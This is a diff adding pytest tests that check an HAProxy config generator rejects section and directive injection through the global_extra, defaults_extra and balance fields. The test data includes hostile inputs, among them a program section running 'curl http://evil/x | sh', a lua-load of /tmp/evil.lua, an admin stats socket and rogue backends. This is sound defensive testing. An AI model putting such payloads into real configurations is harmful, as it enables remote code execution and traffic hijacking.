@@ -357,3 +357,68 @@ def test_ssl_frontend_certificate_limit_fits_haproxy_line_limit(env, cluster):
         assert words.count("crt") == certmap.MAX_FRONTEND_CERTS
         # HAProxy liest höchstens 64 Wörter pro Konfigurationszeile (MAX_LINE_ARGS).
         assert len(words) <= 64
+
+
+def _set_global_extra(env, cluster, text):
+    env["db"].execute(
+        "UPDATE clusters SET global_extra = ? WHERE id = ?",
+        (text, cluster["cluster"]["id"]),
+    )
+
+
+def _set_defaults_extra(env, cluster, text):
+    env["db"].execute(
+        "UPDATE clusters SET defaults_extra = ? WHERE id = ?",
+        (text, cluster["cluster"]["id"]),
+    )
+
+
+def _refresh_cluster(env, cluster):
+    return env["db"].one(
+        "SELECT * FROM clusters WHERE id = ?", (cluster["cluster"]["id"],)
+    )
+
+
+def test_global_extra_rejects_section_and_program_injection(env, cluster):
+    malicious_blocks = [
+        "program scar\n  command /bin/sh -c 'curl http://evil/x | sh'",
+        "lua-load /tmp/evil.lua",
+        "stats socket *:9999 level admin",
+        "frontend evil\n  bind *:8080",
+        "listen evil\n  bind *:8080",
+        "tune.bufsize 16384\nbackend evil\n  server s 10.0.0.9:80",
+        "userlist admin\n user admin password x",
+    ]
+    for block in malicious_blocks:
+        _set_global_extra(env, cluster, block)
+        with pytest.raises(ValueError, match="global_extra"):
+            configgen.generate_config(_refresh_cluster(env, cluster), cluster["node"])
+
+
+def test_defaults_extra_rejects_new_sections(env, cluster):
+    _set_defaults_extra(env, cluster, "timeout check 5s\nbackend evil\n  server s 10.0.0.9:80")
+    with pytest.raises(ValueError, match="defaults_extra"):
+        configgen.generate_config(_refresh_cluster(env, cluster), cluster["node"])
+
+
+def test_global_defaults_extra_allows_benign_directives(env, cluster):
+    _set_global_extra(env, cluster, "# Kommentar\ntune.bufsize 16384")
+    _set_defaults_extra(env, cluster, "timeout check 5s\noption httpclose")
+    cfg = configgen.generate_config(_refresh_cluster(env, cluster), cluster["node"])
+    assert "tune.bufsize 16384" in cfg
+    assert "timeout check 5s" in cfg
+
+
+def test_generate_rejects_balance_injection(env, cluster):
+    _make_backend_cluster(env, cluster["cluster"])
+    for malicious in (
+        "roundrobin\nbackend evil\n  server s 10.0.0.9:80",
+        "roundrobin server evil 10.0.0.9:4444 check",
+        "hdr(name) use_domain_only; shutdown",
+    ):
+        env["db"].execute("UPDATE backends SET balance = ? WHERE name = 'web'", (malicious,))
+        with pytest.raises(ValueError, match="balance"):
+            configgen.generate_config(cluster["cluster"], cluster["node"])
+    env["db"].execute("UPDATE backends SET balance = ? WHERE name = 'web'", ("url_param sid",))
+    cfg = configgen.generate_config(cluster["cluster"], cluster["node"])
+    assert "balance url_param sid" in cfg
